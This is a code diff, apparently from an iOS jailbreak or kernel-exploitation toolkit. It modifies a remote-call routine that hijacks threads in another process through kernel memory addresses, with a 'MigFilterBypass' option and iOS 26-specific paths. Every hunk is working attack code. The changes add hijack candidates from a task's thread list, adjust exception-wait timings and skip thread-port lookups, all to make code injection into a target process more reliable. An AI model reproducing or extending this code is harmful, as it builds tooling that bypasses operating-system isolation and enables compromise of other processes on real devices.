@@ -774,6 +774,11 @@ static void rc_prepare_exception_reply(uint64_t threadAddr)
     if (!terminus_is_active() || off_thread_machine_flags == 0 || off_thread_options == 0) {
         return;
     }
+    if (g_RC_creatingExtraThread && !g_RC_originalThreadOnly &&
+        is_kaddr_valid(g_RC_callThreadAddr) && threadAddr == g_RC_callThreadAddr) {
+        rc_clear_in_mach_exception_on(threadAddr);
+        return;
+    }
     uint64_t seen[16];
     int n = 0;
     uint64_t roots[3] = { threadAddr, g_RC_trojanThreadAddr, g_RC_callThreadAddr };
@@ -2944,7 +2949,9 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             return -1;
         }
         g_RC_callThreadAddr = thread2Addr;
-        callThreadPort = task_find_port_for_thread(g_RC_taskAddr, thread2Addr);
+        callThreadPort = (ios26StubPthread && terminus_is_active())
+            ? 0
+            : task_find_port_for_thread(g_RC_taskAddr, thread2Addr);
         RC_DIAG("thread[1] reuse addr=0x%llx port=0x%llx (0=use TRO-swap park)",
                 (unsigned long long)thread2Addr, (unsigned long long)callThreadPort);
 
@@ -3004,6 +3011,16 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         // on thread_t, not t_tro).
         NSMutableArray<NSNumber *> *candidates = [NSMutableArray new];
         NSArray<NSNumber *> *allThreads = collect_all_task_threads(g_RC_taskAddr);
+        NSUInteger tailWorkers = 0;
+        for (NSNumber *n in [allThreads reverseObjectEnumerator]) {
+            if (tailWorkers >= 4) break;
+            uint64_t a = n.unsignedLongLongValue;
+            if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
+                ![g_RC_threadList containsObject:n] && ![candidates containsObject:n]) {
+                [candidates addObject:n];
+                tailWorkers++;
+            }
+        }
         for (NSNumber *n in g_RC_threadList) {
             uint64_t a = n.unsignedLongLongValue;
             if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
@@ -3042,7 +3059,8 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             }
 
             ExceptionMessage callExc = {0};
-            if (!wait_exception(secondExceptionPort, &callExc, 400, false)) {
+            const int waitMS = (ci < tailWorkers) ? 120 : 250;
+            if (!wait_exception(secondExceptionPort, &callExc, waitMS, false)) {
                 clear_guard_exception(cand);
                 // Reap any boundary trap and return unchanged so candidate isn't wedged.
                 ExceptionMessage late = {0};
